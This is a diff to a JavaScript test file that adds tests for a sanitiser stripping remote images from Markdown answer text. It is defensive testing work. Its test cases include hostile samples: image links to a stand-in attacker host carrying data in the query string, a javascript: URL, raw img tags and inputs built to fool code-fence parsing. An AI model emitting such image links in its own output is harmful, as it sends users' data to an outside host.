@@ -1,6 +1,9 @@
 import assert from 'node:assert/strict';
 import test from 'node:test';
-import { absenceTerms, markdownSection, pathsStatedAbsent, searchName, splitSearchMatches, termsNotInEvidence, unbackedPaths, withoutInterruptionNote } from './answerText.js';
+import { renderToStaticMarkup } from 'react-dom/server';
+import Markdown from 'react-markdown';
+import remarkGfm from 'remark-gfm';
+import { absenceTerms, markdownSection, pathsStatedAbsent, searchName, splitSearchMatches, termsNotInEvidence, unbackedPaths, withoutInterruptionNote, withoutRemoteImages } from './answerText.js';
 
 const ANSWER = [
   '## Direct answer',
@@ -163,4 +166,62 @@ test('a name the sources hold is not offered as missing from the evidence (round
   // Part of a longer name is not the name.
   assert.deepEqual(termsNotInEvidence(['send'], citations), ['send']);
   assert.deepEqual(termsNotInEvidence(['send_file'], []), ['send_file']);
+});
+
+test('withoutRemoteImages turns every form of image into a link or plain text', () => {
+  const definition = '\n\n[id]: https://evil.example/p.png';
+  const cases = [
+    ['See ![diagram](https://evil.example/p.png?d=secret "title").', 'See [image: diagram](https://evil.example/p.png?d=secret).'],
+    ['![](https://evil.example/p.png)', '[image](https://evil.example/p.png)'],
+    ['![a](<https://evil.example/a (1).png>)', '[image: a](https://evil.example/a%20%281%29.png)'],
+    ['[![build](https://evil.example/b.svg)](https://ci.example/run)', '[image: build](https://ci.example/run)'],
+    [`![alt][id]${definition}`, `[image: alt][id]${definition}`],
+    [`![id][]${definition}`, `[image: id][id]${definition}`],
+    [`![id]${definition}`, `[image: id][id]${definition}`],
+    ['Wow!![a](https://evil.example/p.png)', 'Wow! [image: a](https://evil.example/p.png)'],
+    ['![a](javascript:alert(1))', 'image: a'],
+    ['Text <img src="https://evil.example/p.png"> end', 'Text &lt;img src="https://evil.example/p.png"> end'],
+    ['<div style="background:url(https://evil.example/p.png)">x</div>', '&lt;div style="background:url(https://evil.example/p.png)">x&lt;/div>'],
+    // A definition in the text it is pasted into must not complete it.
+    ['![alt][elsewhere]', '!\\[alt][elsewhere]'],
+    // Markdown inside an HTML block is inert until the block is escaped.
+    ['<div>\n![a](https://evil.example/p.png)\n</div>', '&lt;div>\n[image: a](https://evil.example/p.png)\n&lt;/div>'],
+  ];
+  for (const [input, expected] of cases) {
+    assert.equal(withoutRemoteImages(input), expected);
+    assert.equal(withoutRemoteImages(expected), expected);
+  }
+});
+
+test('withoutRemoteImages leaves code, links and ordinary text alone', () => {
+  const image = '![a](https://example.com/p.png) <img src="https://example.com/p.png">';
+  for (const text of [
+    `\`\`\`md\n${image}\n\`\`\``,
+    `~~~\n${image}\n\`\`\`\n${image}\n~~~`,
+    `- item\n\n  \`\`\`\n  ${image}\n  \`\`\``,
+    `Write \`${image}\` or \`\`a \` ${image}\`\`.`,
+    'A [link](https://example.com), <https://example.com>, a < b, H<sub>2</sub>O and one<br>two.',
+    '',
+  ]) assert.equal(withoutRemoteImages(text), text);
+  assert.equal(withoutRemoteImages(undefined), '');
+});
+
+test('withoutRemoteImages is not fooled by text that only looks like a code fence', () => {
+  const image = '![a](https://evil.example/p.png)';
+  const link = '[image: a](https://evil.example/p.png)';
+  for (const prefix of [
+    '```inline``` code\n\n',                     // backticks in the info string: not a fence
+    '- ```\n  code\n  ```\n\n',                  // fence opened inside a list item
+    '```\n```js\n```\n\n',                       // "```js" does not close a fence
+    '````\n```\n````\n\n',                       // a shorter run does not close a fence
+    '\\`',                                       // an escaped backtick opens no code span
+  ]) assert.equal(withoutRemoteImages(`${prefix}${image} \``), `${prefix}${link} \``);
+});
+
+test('withoutRemoteImages settles on hostile input without leaving an image', () => {
+  const hostile = '<div>\n```\n</div>\n\n'.repeat(12) + '![a](https://evil.example/p.png)\n<img src=x>\n';
+  const result = withoutRemoteImages(hostile);
+  assert.equal(withoutRemoteImages(result), result);
+  const html = renderToStaticMarkup(Markdown({ children: result, remarkPlugins: [remarkGfm] }));
+  assert.ok(!html.includes('<img'), html);
 });
